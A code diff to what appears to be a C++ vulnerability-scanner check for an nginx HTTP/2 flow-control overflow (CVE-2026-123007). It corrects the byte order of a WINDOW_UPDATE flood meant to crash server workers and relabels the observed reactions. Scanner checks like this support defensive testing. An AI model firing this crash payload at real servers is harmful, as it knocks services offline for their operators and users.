@@ -166,9 +166,11 @@ public:
             }
             else {
                 h2_confirmed++;
+                const char* outcome = h2_result == 1   ? "no reaction (overflow ignored)"
+                                      : h2_result == 2 ? "connection lost (worker crash?)"
+                                      :                  "GOAWAY (graceful worker restart)";
                 context.log("nginx-h2: " + host + ":" + std::to_string(port) + note +
-                            " | h2 overflow: " +
-                            (h2_result == 1 ? "worker survived" : "worker crashed/reset"));
+                            " | h2 overflow: " + outcome);
             }
         };
 
@@ -182,8 +184,8 @@ public:
     }
 
 private:
-    // 0 = no HTTP/2, 1 = h2 and worker survived, 2 = h2 and worker crashed
-    // (connection reset/GOAWAY during the overflow).
+    // 0 = no HTTP/2, 1 = h2, overflow sent, no reaction (ignored),
+    // 2 = connection lost (worker crash), 3 = GOAWAY (graceful restart).
     int send_h2_overflow(const std::string& host, int port, bool tls) {
         const int fd = ::socket(AF_INET, SOCK_STREAM, 0);
         if (fd < 0) {
@@ -251,22 +253,23 @@ private:
 
             // WINDOW_UPDATE flood: two increments of 2^31-1 push the
             // connection window past the threshold CVE-2026-123007 overflows.
-            const uint32_t increment = 0x7FFFFFFF;
+            // The payload is a big-endian uint32 on the wire.
+            const uint8_t increment_be[4] = {0x7F, 0xFF, 0xFF, 0xFF};
             std::vector<uint8_t> window_update;
-            write_h2_frame(window_update, 8 /*WINDOW_UPDATE*/, 0, 0,
-                           reinterpret_cast<const uint8_t*>(&increment), 4);
-            write_h2_frame(window_update, 8, 0, 0,
-                           reinterpret_cast<const uint8_t*>(&increment), 4);
+            write_h2_frame(window_update, 8 /*WINDOW_UPDATE*/, 0, 0, increment_be, 4);
+            write_h2_frame(window_update, 8, 0, 0, increment_be, 4);
             if (!send_all(window_update.data(), window_update.size())) {
                 result = 2;
                 break;
             }
 
-            // Observe the reaction: reset/close/GOAWAY = worker crash.
+            // Observe the reaction: a lost connection means the worker died;
+            // a GOAWAY frame means a graceful shutdown (worker restarted);
+            // silence means the overflow was ignored.
             pollfd descriptor{fd, POLLIN, 0};
             const int ready = ::poll(&descriptor, 1, 1500);
             if (ready > 0 && (descriptor.revents & (POLLERR | POLLHUP))) {
-                result = 2;
+                result = 2; // connection lost: worker crash
             }
             else if (ready > 0) {
                 uint8_t reaction[64];
@@ -274,11 +277,10 @@ private:
                     ssl ? ::SSL_read(ssl, reaction, sizeof(reaction))
                         : ::recv(fd, reaction, sizeof(reaction), 0);
                 if (reaction_length <= 0) {
-                    result = 2;
+                    result = 2; // connection lost: worker crash
                 }
                 else if (reaction_length >= 9 && reaction[3] == 7) {
-                    // GOAWAY: graceful shutdown, worker died and restarted.
-                    result = 2;
+                    result = 3; // GOAWAY: graceful shutdown, worker restarted
                 }
             }
         } while (false);
